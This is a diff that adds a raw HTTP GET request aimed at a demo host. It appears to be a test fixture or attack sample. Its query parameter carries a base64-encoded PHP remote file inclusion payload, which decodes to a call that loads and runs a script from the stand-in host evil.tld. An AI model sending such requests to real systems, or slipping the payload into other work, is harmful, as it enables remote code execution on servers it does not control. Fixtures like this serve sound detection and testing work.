@@ -1,0 +1,4 @@
+GET /a?q=cmVxdWlyZV9vbmNlKCdodHRwOi8vZXZpbC50bGQveC5waHAnKQ%3D%3D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
